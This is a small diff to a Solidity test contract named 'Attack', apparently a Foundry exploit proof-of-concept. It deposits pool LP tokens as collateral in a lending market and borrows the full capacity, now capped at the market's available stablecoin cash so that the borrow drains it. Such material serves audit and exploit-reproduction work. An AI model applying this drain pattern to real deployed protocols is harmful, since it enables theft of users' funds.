@@ -113,6 +113,8 @@ contract Attack is Test {
         uint256 lp = pool.join{value: 10_000e18}(1);
         market.depositCollateral(lp);
         uint256 cap = market.borrowCapacity(address(this));
+        uint256 cash = stable.balanceOf(address(market));
+        if (cap > cash) cap = cash;
         emit log_named_uint("lp minted", lp);
         emit log_named_uint("borrow capacity", cap);
         if (cap > 0) market.borrow(cap);
